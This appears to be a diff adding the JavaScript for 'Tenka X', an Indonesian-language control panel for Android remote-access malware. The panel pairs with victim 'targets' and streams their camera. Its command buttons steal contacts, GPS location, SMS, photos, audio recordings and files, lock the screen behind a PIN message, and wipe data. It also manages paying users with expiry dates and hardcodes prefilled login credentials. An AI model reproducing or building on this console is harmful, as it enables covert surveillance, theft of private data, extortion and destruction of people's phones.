+            document.querySelectorAll('.nav-item').forEach(n => n.classList.remove('active'));
+            document.querySelector(`.nav-item[onclick*="${sectionId}"]`)?.classList.add('active');
+            if (sectionId === 'pairingSection') generatePairingCode();
+        }
+
+        // ========== WEBSOCKET ==========
+        function connectWebSocket() {
+            try {
+                wsConnection = new WebSocket(WS_URL);
+                wsConnection.onopen = () => {
+                    wsConnection.send(JSON.stringify({ type: 'auth', username: currentUser }));
+                    document.getElementById('connectionStatus').textContent = 'CONNECTED';
+                    isOfflineMode = false;
+                };
+                wsConnection.onmessage = (e) => {
+                    try {
+                        const data = JSON.parse(e.data);
+                        if (data.type === 'frame') {
+                            document.getElementById('streamImg').src = 'data:image/jpeg;base64,' + data.data;
+                        } else if (data.type === 'result') {
+                            showToast('Result: ' + data.data, 'info');
+                        } else if (data.type === 'target_connected') {
+                            document.getElementById('pairingTargetStatus').textContent = '✅ Target connected!';
+                            document.getElementById('pairingStatusBadge').textContent = '● CONNECTED';
+                            document.getElementById('pairingStatusBadge').className = 'status-badge online';
+                            showToast('Target connected!', 'success');
+                            loadTargets();
+                        }
+                    } catch (err) {}
+                };
+                wsConnection.onclose = () => {
+                    document.getElementById('connectionStatus').textContent = 'OFFLINE';
+                    isOfflineMode = true;
+                    setTimeout(connectWebSocket, 5000);
+                };
+            } catch (e) { 
+                document.getElementById('connectionStatus').textContent = 'OFFLINE';
+                isOfflineMode = true;
+                setTimeout(connectWebSocket, 5000); 
+            }
+        }
+
+        // ========== PAIRING CODE GENERATOR ==========
+        function generatePairingCode() {
+            const uppercase = 'ABCDEFGHIJKLMNOPQRSTUVWXYZ';
+            const lowercase = 'abcdefghijklmnopqrstuvwxyz';
+            const numbers = '0123456789';
+            
+            let code = '';
+            for (let i = 0; i < 3; i++) {
+                code += uppercase.charAt(Math.floor(Math.random() * uppercase.length));
+            }
+            code += '-';
+            for (let i = 0; i < 6; i++) {
+                code += numbers.charAt(Math.floor(Math.random() * numbers.length));
+            }
+            code += '-';
+            for (let i = 0; i < 2; i++) {
+                code += lowercase.charAt(Math.floor(Math.random() * lowercase.length));
+            }
+            
+            pairingCode = code;
+            
+            const parts = code.split('-');
+            document.getElementById('pairingCodeDisplay').innerHTML = `
+                <span class="highlight">${parts[0]}</span>-<span class="highlight">${parts[1]}</span>-<span class="highlight">${parts[2]}</span>
+            `;
+            
+            document.getElementById('pairingTargetStatus').textContent = '⏳ Waiting for target...';
+            document.getElementById('pairingStatusBadge').textContent = '● WAITING';
+            document.getElementById('pairingStatusBadge').className = 'status-badge warning';
+
+            if (wsConnection && wsConnection.readyState === WebSocket.OPEN) {
+                wsConnection.send(JSON.stringify({
+                    type: 'generate_pairing',
+                    code: pairingCode,
+                    username: currentUser
+                }));
+            } else {
+                showToast('⚠️ Server offline, pairing code disimpan lokal', 'warning');
+                // Simpan ke localStorage
+                const savedCodes = JSON.parse(localStorage.getItem('tenka_pairing_codes') || '[]');
+                savedCodes.push({ code: pairingCode, username: currentUser, timestamp: Date.now() });
+                localStorage.setItem('tenka_pairing_codes', JSON.stringify(savedCodes));
+            }
+            showToast('Pairing code generated: ' + pairingCode, 'success');
+        }
+
+        // ========== LOAD TARGETS ==========
+        async function loadTargets() {
+            try {
+                const url = API_URL + '?action=get_targets&username=' + currentUser;
+                const response = await fetch(url);
+                const data = await response.json();
+                if (data.status === 'ok') {
+                    targets = data.targets || [];
+                    renderTargets(targets);
+                    document.getElementById('navTargetBadge').textContent = targets.length;
+                    document.getElementById('totalTargets').textContent = targets.length;
+                    const online = targets.filter(t => t.status === 'online').length;
+                    document.getElementById('onlineTargets').textContent = online;
+                    // Save to local storage
+                    targets.forEach(t => saveTargetToLocal(t));
+                }
+            } catch (e) {
+                // Load from localStorage
+                const savedTargets = JSON.parse(localStorage.getItem('tenka_targets') || '[]');
+                targets = savedTargets.filter(t => t.owner === currentUser || !t.owner);
+                renderTargets(targets);
+                updateStats();
+                showToast('⚠️ Offline mode - data dari cache', 'warning');
+            }
+        }
+
+        function renderTargets(list) {
+            const container = document.getElementById('targetList');
+            container.innerHTML = '';
+            if (list.length === 0) {
+                container.innerHTML = `<div class="empty-state"><i class="fas fa-inbox"></i><span>No targets registered</span></div>`;
+                return;
+            }
+            list.forEach(target => {
+                const card = document.createElement('div');
+                card.className = 'target-card';
+                const isOnline = target.status === 'online';
+                card.innerHTML = `
+                    <div class="target-icon"><i class="fas fa-${isOnline ? 'wifi' : 'power-off'}"></i></div>
+                    <div class="target-name">${target.device_name || 'Unknown'}</div>
+                    <div class="target-id">${target.device_id || 'N/A'}</div>
+                    <div class="target-meta">
+                        <div class="target-status"><span class="dot ${isOnline ? 'online' : 'offline'}"></span>${isOnline ? 'ONLINE' : 'OFFLINE'}</div>
+                        <div class="target-time">${target.last_seen ? new Date(target.last_seen).toLocaleString() : 'Never'}</div>
+                    </div>
+                `;
+                card.onclick = () => showTargetDetail(target.device_id, target.device_name, isOnline);
+                container.appendChild(card);
+            });
+        }
+
+        function filterTargets() {
+            const search = document.getElementById('searchTarget').value.toLowerCase();
+            const filtered = targets.filter(t => (t.device_name || '').toLowerCase().includes(search) || (t.device_id || '').toLowerCase().includes(search));
+            renderTargets(filtered);
+        }
+
+        // ========== TARGET DETAIL ==========
+        function showTargetDetail(id, name, isOnline) {
+            currentTarget = id;
+            document.getElementById('targetSection').classList.remove('active');
+            let detailSection = document.getElementById('detailSection');
+            if (!detailSection) {
+                detailSection = document.createElement('section');
+                detailSection.id = 'detailSection';
+                detailSection.className = 'section';
+                detailSection.innerHTML = `
+                    <div class="section-header">
+                        <button onclick="closeDetail()" style="background:var(--bg-primary);border:1px solid var(--border-color);border-radius:10px;color:var(--text-secondary);padding:8px 12px;cursor:pointer;"><i class="fas fa-arrow-left"></i></button>
+                        <h2 id="detailTargetName" style="flex:1;">TARGET</h2>
+                        <span id="detailTargetStatus" class="status-badge online">ONLINE</span>
+                    </div>
+                    <div class="command-grid">
+                        <button class="cmd-btn" onclick="sendCommand('ambil_kontak')"><i class="fas fa-address-book"></i><span>Kontak</span></button>
+                        <button class="cmd-btn" onclick="sendCommand('ambil_lokasi')"><i class="fas fa-map-marker-alt"></i><span>GPS</span></button>
+                        <button class="cmd-btn" onclick="sendCommand('ambil_sms')"><i class="fas fa-envelope"></i><span>SMS</span></button>
+                        <button class="cmd-btn" onclick="sendCommand('ambil_foto')"><i class="fas fa-camera"></i><span>Foto</span></button>
+                        <button class="cmd-btn" onclick="sendCommand('rekam_suara')"><i class="fas fa-microphone"></i><span>Rekam</span></button>
+                        <button class="cmd-btn danger" onclick="showLockScreenDialog()"><i class="fas fa-lock"></i><span>Kunci</span></button>
+                        <button class="cmd-btn success" onclick="showUnlockDialog()"><i class="fas fa-unlock"></i><span>Buka</span></button>
+                        <button class="cmd-btn warning" onclick="sendCommand('vibrate')"><i class="fas fa-mobile-alt"></i><span>Getar</span></button>
+                        <button class="cmd-btn danger" onclick="sendCommand('siren')"><i class="fas fa-bullhorn"></i><span>Siren</span></button>
+                        <button class="cmd-btn warning" onclick="sendCommand('senter|strobe')"><i class="fas fa-lightbulb"></i><span>Senter</span></button>
+                        <button class="cmd-btn" onclick="sendCommand('akses_hp')"><i class="fas fa-folder-open"></i><span>File</span></button>
+                        <button class="cmd-btn danger" onclick="if(confirm('Wipe data?'))sendCommand('hapus_data')"><i class="fas fa-bomb"></i><span>Wipe</span></button>
+                    </div>
+                    <div style="background:var(--bg-card);border:1px solid var(--border-color);border-radius:var(--radius);padding:15px;min-height:80px;font-family:'Roboto Mono',monospace;font-size:0.75rem;color:var(--text-secondary);" id="commandResult">
+                        <div style="text-align:center;color:var(--text-secondary);opacity:0.5;"><i class="fas fa-terminal"></i> Awaiting commands...</div>
+                    </div>
+                `;
+                document.querySelector('.content').appendChild(detailSection);
+            }
+            detailSection.classList.add('active');
+            document.getElementById('detailTargetName').textContent = name;
+            const badge = document.getElementById('detailTargetStatus');
+            badge.textContent = isOnline ? 'ONLINE' : 'OFFLINE';
+            badge.className = 'status-badge ' + (isOnline ? 'online' : 'offline');
+            document.getElementById('commandResult').innerHTML = '<div style="text-align:center;color:var(--text-secondary);opacity:0.5;"><i class="fas fa-terminal"></i> Awaiting commands...</div>';
+        }
+
+        function closeDetail() {
+            document.getElementById('detailSection')?.classList.remove('active');
+            document.getElementById('targetSection').classList.add('active');
+            currentTarget = '';
+        }
+
+        // ========== SEND COMMAND ==========
+        async function sendCommand(command) {
+            if (!currentTarget) { showToast('Select target first!', 'warning'); return; }
+            const resultDiv = document.getElementById('commandResult');
+            resultDiv.innerHTML = `⏳ Sending: ${command}...`;
+
+            if (isOfflineMode) {
+                resultDiv.innerHTML = `⚠️ Offline mode - command disimpan lokal`;
+                // Simpan command ke localStorage
+                const savedCommands = JSON.parse(localStorage.getItem('tenka_commands') || '[]');
+                savedCommands.push({ target_id: currentTarget, command: command, timestamp: Date.now() });
+                localStorage.setItem('tenka_commands', JSON.stringify(savedCommands));
+                showToast('⚠️ Command saved locally (server offline)', 'warning');
+                return;
+            }
+
+            const formData = new FormData();
+            formData.append('action', 'send_command');
+            formData.append('target_id', currentTarget);
+            formData.append('command', command);
+            formData.append('sender', currentUser);
+
+            try {
+                const response = await fetch(API_URL, { method: 'POST', body: formData });
+                const data = await response.json();
+                if (data.status === 'ok') {
+                    resultDiv.innerHTML = `✅ Command sent: ${command}`;
+                    showToast('Command sent: ' + command, 'success');
+                } else {
+                    resultDiv.innerHTML = `❌ Failed: ${data.message}`;
+                }
+            } catch (e) {
+                resultDiv.innerHTML = `⚠️ Server offline - command saved locally`;
+                const savedCommands = JSON.parse(localStorage.getItem('tenka_commands') || '[]');
+                savedCommands.push({ target_id: currentTarget, command: command, timestamp: Date.now() });
+                localStorage.setItem('tenka_commands', JSON.stringify(savedCommands));
+                showToast('⚠️ Command saved locally (server offline)', 'warning');
+            }
+        }
+
+        // ========== LOCK / UNLOCK ==========
+        function showLockScreenDialog() {
+            if (!currentTarget) { showToast('Select target!', 'warning'); return; }
+            document.getElementById('lockDialog').style.display = 'flex';
+        }
+
+        function executeLockScreen() {
+            const pin = document.getElementById('lockPin').value;
+            const msg = document.getElementById('lockMessage').value || '🔒 LOCKED BY TENKA X';
+            if (!pin || pin.length < 4) { showToast('PIN min 4 digit!', 'warning'); return; }
+            sendCommand(`kunci_layar|${pin}|${msg}`);
+            closeModal('lockDialog');
+        }
+
+        function showUnlockDialog() {
+            if (!currentTarget) { showToast('Select target!', 'warning'); return; }
+            document.getElementById('unlockDialog').style.display = 'flex';
+        }
+
+        function executeUnlock() {
+            const pin = document.getElementById('unlockPin').value;
+            if (!pin || pin.length < 4) { showToast('PIN min 4 digit!', 'warning'); return; }
+            sendCommand(`buka_kunci|${pin}`);
+            closeModal('unlockDialog');
+        }
+
+        // ========== MODAL ==========
+        function closeModal(id) { document.getElementById(id).style.display = 'none'; }
+        document.addEventListener('keydown', (e) => { if (e.key === 'Escape') document.querySelectorAll('.modal').forEach(m => m.style.display = 'none'); });
+
+        // ========== USER MANAGEMENT (dengan fallback) ==========
+        function showUserManagement() { loadUsers(); }
+
+        async function loadUsers() {
+            try {
+                const url = API_URL + '?action=user_management&sub_action=list';
+                const response = await fetch(url);
+                const data = await response.json();
+                if (data.status === 'ok') {
+                    users = data.users || [];
+                    document.getElementById('navUserBadge').textContent = users.length;
+                    document.getElementById('totalUsers').textContent = users.length;
+                    renderUsers(users);
+                }
+            } catch (e) {
+                // Load from localStorage
+                const savedUsers = JSON.parse(localStorage.getItem('tenka_users') || '[]');
+                users = savedUsers;
+                renderUsers(users);
+                showToast('⚠️ Offline - data dari cache', 'warning');
+            }
+        }
+
+        function renderUsers(list) {
+            const container = document.getElementById('userList');
+            container.innerHTML = '';
+            if (list.length === 0) { container.innerHTML = '<p style="color:var(--text-secondary);">No users</p>'; return; }
+            list.forEach(user => {
+                const card = document.createElement('div');
+                card.className = 'user-card';
+                const roleClass = user.role.toLowerCase();
+                card.innerHTML = `
+                    <div class="user-info">
+                        <span class="username">${user.username}</span>
+                        <span class="role-tag ${roleClass}">${user.role.toUpperCase()}</span>
+                        <span style="font-size:0.55rem;color:var(--text-secondary);">Exp: ${user.expiry || '∞'}</span>
+                    </div>
+                    <button class="btn-delete" onclick="deleteUser('${user.username}')"><i class="fas fa-trash-alt"></i></button>
+                `;
+                container.appendChild(card);
+            });
+        }
+
+        async function createUser() {
+            const username = document.getElementById('newUsername').value.trim();
+            const password = document.getElementById('newPassword').value.trim();
+            const role = document.getElementById('newRole').value;
+            const expiry = document.getElementById('newExpiry').value || 30;
+            if (!username || !password) { showToast('Username & password required!', 'warning'); return; }
+
+            if (isOfflineMode) {
+                // Save locally
+                const savedUsers = JSON.parse(localStorage.getItem('tenka_users') || '[]');
+                savedUsers.push({ username, password, role, expiry: Date.now() + (expiry * 86400000) });
+                localStorage.setItem('tenka_users', JSON.stringify(savedUsers));
+                loadUsers();
+                showToast('✅ User created locally (offline mode)', 'success');
+                return;
+            }
+
+            const formData = new FormData();
+            formData.append('action', 'user_management');
+            formData.append('sub_action', 'create');
+            formData.append('username', username);
+            formData.append('password', password);
+            formData.append('role', role);
+            formData.append('expiry', expiry);
+            formData.append('created_by', currentUser);
+
+            try {
+                const response = await fetch(API_URL, { method: 'POST', body: formData });
+                const data = await response.json();
+                showToast(data.message, data.status === 'ok' ? 'success' : 'error');
+                if (data.status === 'ok') {
+                    document.getElementById('newUsername').value = '';
+                    document.getElementById('newPassword').value = '';
+                    loadUsers();
+                    // Save to local
+                    saveUserToLocal(username, password, role);
+                }
+            } catch (e) {
+                // Fallback: save locally
+                const savedUsers = JSON.parse(localStorage.getItem('tenka_users') || '[]');
+                savedUsers.push({ username, password, role, expiry: Date.now() + (expiry * 86400000) });
+                localStorage.setItem('tenka_users', JSON.stringify(savedUsers));
+                loadUsers();
+                showToast('✅ User created locally (server offline)', 'success');
+            }
+        }
+
+        async function deleteUser(username) {
+            if (!confirm(`Delete user "${username}"?`)) return;
+            
+            if (isOfflineMode) {
+                let savedUsers = JSON.parse(localStorage.getItem('tenka_users') || '[]');
+                savedUsers = savedUsers.filter(u => u.username !== username);
+                localStorage.setItem('tenka_users', JSON.stringify(savedUsers));
+                loadUsers();
+                showToast('✅ User deleted locally', 'success');
+                return;
+            }
+
+            const formData = new FormData();
+            formData.append('action', 'user_management');
+            formData.append('sub_action', 'delete');
+            formData.append('username', username);
+            formData.append('created_by', currentUser);
+            try {
+                const response = await fetch(API_URL, { method: 'POST', body: formData });
+                const data = await response.json();
+                showToast(data.message, data.status === 'ok' ? 'success' : 'error');
+                if (data.status === 'ok') loadUsers();
+            } catch (e) {
+                // Fallback: delete locally
+                let savedUsers = JSON.parse(localStorage.getItem('tenka_users') || '[]');
+                savedUsers = savedUsers.filter(u => u.username !== username);
+                localStorage.setItem('tenka_users', JSON.stringify(savedUsers));
+                loadUsers();
+                showToast('✅ User deleted locally', 'success');
+            }
+        }
+
+        // ========== HOSTING CONFIG ==========
+        function saveHostingConfig() {
+            const url = document.getElementById('hostingUrl').value;
+            if (!url) { showToast('URL cannot be empty!', 'warning'); return; }
+            localStorage.setItem('tenka_hosting_url', url);
+            showToast('Hosting URL saved!', 'success');
+        }
+
+        function generateAPK() {
+            const url = localStorage.getItem('tenka_hosting_url') || document.getElementById('hostingUrl').value || 'wss://your-server.com:8080';
+            showToast('APK generation feature: Configure with URL: ' + url, 'info');
+        }
+
+        // ========== STATS ==========
+        function updateStats() {
+            const online = targets.filter(t => t.status === 'online').length;
+            document.getElementById('totalTargets').textContent = targets.length;
+            document.getElementById('onlineTargets').textContent = online;
+            document.getElementById('totalUsers').textContent = users.length;
+        }
+
+        // ========== TOAST ==========
+        function showToast(message, type = 'info') {
+            let container = document.getElementById('toastContainer');
+            if (!container) {
+                container = document.createElement('div');
+                container.id = 'toastContainer';
+                document.body.appendChild(container);
+            }
+            const el = document.createElement('div');
+            el.className = `toast-item ${type}`;
+            const icons = { success: 'check-circle', error: 'exclamation-circle', warning: 'exclamation-triangle', info: 'info-circle' };
+            el.innerHTML = `<i class="fas fa-${icons[type] || icons.info}" style="font-size:18px;"></i><span>${message}</span>`;
+            container.appendChild(el);
+            setTimeout(() => {
+                el.style.animation = 'slideOutRight 0.3s ease forwards';
+                setTimeout(() => el.remove(), 300);
+            }, 4000);
+        }
+
+        // ========== KEYBOARD ==========
+        document.addEventListener('keydown', (e) => {
+            if (e.key === 'Enter' && document.getElementById('loginPage').classList.contains('active')) login();
+            if (e.key === 'Escape') closeDetail();
+        });
+
+        // ========== LOAD HOSTING URL ==========
+        document.addEventListener('DOMContentLoaded', () => {
+            const saved = localStorage.getItem('tenka_hosting_url');
+            if (saved) document.getElementById('hostingUrl').value = saved;
+            
+            // Pre-fill login
+            document.getElementById('username').value = 'Remon';
+            document.getElementById('password').value = '3456';
+        });
+
+        // ========== GENERATE PAIRING ON LOAD ==========
+        setTimeout(generatePairingCode, 1000);
+    </script>
+</body>
+</html>
